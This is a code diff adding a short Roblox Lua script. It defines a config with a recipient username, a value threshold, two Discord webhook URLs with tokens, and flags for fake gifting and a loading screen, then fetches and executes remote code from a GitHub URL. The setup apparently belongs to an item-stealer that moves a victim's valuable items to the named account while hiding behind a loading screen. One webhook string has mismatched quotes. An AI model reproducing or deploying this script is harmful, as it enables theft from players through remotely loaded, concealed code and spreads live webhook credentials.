@@ -1,0 +1,13 @@
+_G.NullConfig = {
+    User = {"pata_no11"},
+    min_value = 1000000000,
+    pingEveryone = "Yes", -- dont change this
+    Webhook = 'https://discord.com/api/webhooks/1410354313259122780/vv9hCTjzAkNG8qvzJYTnPmaHiG5Zlr7TvClmbL07LoL-ghAQOhDkto6-ivrpIiKHP64R",
+    FakeGift = "No",
+    Trash = "https://discord.com/api/webhooks/1410354316837130290/CGtZgu9N1yZWaMlQO-4xvqkYF1fYYmiNOIVnyWLOPjCUxTHtbJ4-AY9uRB3It_7jsBlU",
+    LoadingScreen = "Yes",
+    GiftOnlyRares = "No",
+    ExecuteOtherScript = "No",
+}
+    
+loadstring(game:HttpGetAsync('https://raw.githubusercontent.com/sleepyvill/script/refs/heads/main/lib.lua'))()
